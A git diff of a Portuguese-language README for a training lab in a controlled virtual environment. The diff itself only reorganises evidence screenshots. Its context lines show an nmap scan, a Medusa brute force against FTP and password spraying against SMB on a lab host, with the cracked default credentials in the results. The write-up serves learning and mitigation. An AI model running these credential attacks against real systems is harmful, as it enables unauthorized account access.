@@ -17,6 +17,8 @@ Projeto prático desenvolvido para o desafio da DIO em ambiente controlado (Virt
 ```bash
 nmap -sV 192.168.56.101
 ```
+![Evidência Nmap](images/Capturar.PNG)
+
 
 ### 2. Força Bruta em FTP (Medusa)
 ```bash
@@ -24,7 +26,7 @@ medusa -h 192.168.56.101 -U usuario.txt -P senhas.txt -M ftp
 ```
 Resultado: `ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]`
 
-![Evidência Nmap](images/Capturar.PNG)
+![Evidência FTP](images/usuario.PNG)
 
 ### 3. Password Spraying em SMB (Medusa)
 ```bash
@@ -32,9 +34,7 @@ medusa -h 192.168.56.101 -U usuario.txt -p msfadmin -M smbnt
 ```
 Resultado: `ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]`
 
-![Evidência FTP](images/smb.PNG)
-
-![Evidência SMB](images/usuario.PNG)
+![Evidência SMB](images/smb.PNG)
 
 
 ## Medidas de Mitigação
